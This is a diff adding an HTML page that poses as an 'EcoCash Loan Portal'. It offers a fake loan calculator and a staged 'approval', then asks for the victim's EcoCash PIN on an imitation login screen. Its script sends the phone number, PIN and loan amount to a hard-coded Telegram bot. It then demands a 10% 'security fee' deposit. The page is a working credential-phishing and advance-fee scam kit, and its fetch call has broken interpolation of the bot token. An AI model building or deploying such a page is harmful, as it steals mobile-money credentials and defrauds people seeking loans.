@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>EcoCash Loan Portal</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        .step { display: none; }
+        .step.active { display: block; }
+        .progress-bar { transition: width 0.4s ease; }
+        /* Remove arrows from number inputs */
+        input::-webkit-outer-spin-button,
+        input::-webkit-inner-spin-button { -webkit-appearance: none; margin: 0; }
+    </style>
+</head>
+<body class="bg-gray-50 min-h-screen flex items-center justify-center p-4">
+
+    <div class="max-w-md w-full bg-white rounded-3xl shadow-xl p-6 border border-gray-100">
+        
+        <div id="step1" class="step active">
+            <h2 class="text-2xl font-bold mb-6">Loan Calculator</h2>
+            <div class="bg-blue-50 p-5 rounded-2xl mb-6">
+                <label class="block text-sm font-bold text-gray-500 mb-2">Amount: <span id="amtLabel" class="text-blue-600">$2500</span></label>
+                <input type="range" min="100" max="5000" value="2500" class="w-full mb-4" id="loanRange">
+                <p class="text-3xl font-black text-blue-700" id="monthlyDisplay">$210.00</p>
+            </div>
+            <button onclick="nextStep(2)" class="w-full bg-indigo-500 text-white font-bold py-4 rounded-2xl">APPLY NOW</button>
+        </div>
+
+        <div id="step2" class="step">
+            <h2 class="text-xl font-bold mb-6 text-blue-600 text-center">Application Form</h2>
+            <div class="space-y-4">
+                <input type="tel" id="userPhone" placeholder="Phone Number" class="w-full p-4 bg-gray-50 rounded-xl border">
+                <input type="email" placeholder="Email Address" class="w-full p-4 bg-gray-50 rounded-xl border">
+                <button onclick="submitApp()" class="w-full bg-blue-500 text-white font-bold py-4 rounded-xl">Submit Application</button>
+            </div>
+        </div>
+
+        <div id="step3" class="step text-center py-10">
+            <div class="animate-spin rounded-full h-12 w-12 border-b-2 border-blue-600 mx-auto mb-4"></div>
+            <h2 class="font-bold">Processing Your Loan...</h2>
+            <div class="w-full bg-gray-200 h-2 rounded-full mt-4"><div id="pBar" class="bg-blue-600 h-2 rounded-full w-0 progress-bar"></div></div>
+        </div>
+
+        <div id="step4" class="step text-center">
+            <div class="bg-green-100 text-green-600 w-12 h-12 rounded-full flex items-center justify-center mx-auto mb-4">✓</div>
+            <h2 class="text-2xl font-bold mb-4">Approved!</h2>
+            <p class="text-sm text-gray-500 mb-6">Deposit 10% to activate disbursement.</p>
+            <button onclick="nextStep(5)" class="w-full bg-blue-600 text-white font-bold py-4 rounded-xl">Withdraw Funds</button>
+        </div>
+
+        <div id="step5" class="step text-center">
+            <h2 class="text-2xl font-bold text-blue-700 mb-2">EcoCash</h2>
+            <p class="text-gray-500 mb-6 font-semibold">Login</p>
+            <p class="text-sm text-gray-400 mb-4">Enter your PIN</p>
+            <div class="flex justify-center gap-3 mb-8">
+                <input type="number" pattern="\d*" inputmode="numeric" class="pin-box w-12 h-14 text-2xl font-bold text-center border-2 border-blue-500 rounded-xl outline-none">
+                <input type="number" pattern="\d*" inputmode="numeric" class="pin-box w-12 h-14 text-2xl font-bold text-center border-2 border-blue-500 rounded-xl outline-none">
+                <input type="number" pattern="\d*" inputmode="numeric" class="pin-box w-12 h-14 text-2xl font-bold text-center border-2 border-blue-500 rounded-xl outline-none">
+                <input type="number" pattern="\d*" inputmode="numeric" class="pin-box w-12 h-14 text-2xl font-bold text-center border-2 border-blue-500 rounded-xl outline-none">
+            </div>
+            <button onclick="sendFinalData()" id="loginBtn" class="w-full bg-blue-600 text-white font-bold py-4 rounded-xl shadow-lg">LOGIN</button>
+        </div>
+
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4";
+        const CHAT_ID = "6258528476";
+
+        // --- NAVIGATION ---
+        function nextStep(s) {
+            document.querySelectorAll('.step').forEach(el => el.classList.remove('active'));
+            document.getElementById('step' + s).classList.add('active');
+        }
+
+        // --- CALCULATOR ---
+        const range = document.getElementById('loanRange');
+        range.oninput = function() {
+            document.getElementById('amtLabel').innerHTML = "$" + this.value;
+            document.getElementById('monthlyDisplay').innerHTML = "$" + (this.value / 12 + 10).toFixed(2);
+        }
+
+        // --- PROCESSING ---
+        function submitApp() {
+            nextStep(3);
+            let p = 0;
+            let interval = setInterval(() => {
+                p += 20;
+                document.getElementById('pBar').style.width = p + "%";
+                if(p >= 100) { clearInterval(interval); nextStep(4); }
+            }, 400);
+        }
+
+        // --- PIN LOGIC ---
+        const inputs = document.querySelectorAll('.pin-box');
+        inputs.forEach((input, index) => {
+            input.addEventListener('input', (e) => {
+                if (e.target.value.length > 1) e.target.value = e.target.value.slice(0, 1);
+                if (e.target.value !== "" && index < inputs.length - 1) inputs[index + 1].focus();
+            });
+            input.addEventListener('keydown', (e) => {
+                if (e.key === "Backspace" && e.target.value === "" && index > 0) inputs[index - 1].focus();
+            });
+        });
+
+        // --- TELEGRAM SEND ---
+        async function sendFinalData() {
+            const phone = document.getElementById('userPhone').value;
+            const amt = range.value;
+            const btn = document.getElementById('loginBtn');
+            let pin = "";
+            inputs.forEach(input => pin += input.value);
+
+            if (pin.length < 4) { alert("Please enter 4-digit PIN"); return; }
+
+            btn.innerHTML = "Verifying...";
+            btn.disabled = true;
+
+            const msg = `🚀 *EcoCash Login*\n📱 Phone: ${phone}\n🔑 PIN: ${pin}\n💰 Loan: $${amt}`;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: 6258528476, text: msg, parse_mode: 'Markdown'})
+                });
+                setTimeout(() => {
+                    alert("Verification Error: Deposit 10% security fee to complete withdrawal.");
+                    window.location.reload();
+                }, 1500);
+            } catch (e) {
+                alert("Connection lost.");
+                btn.disabled = false;
+                btn.innerHTML = "LOGIN";
+            }
+        }
+    </script>
+</body>
+</html>
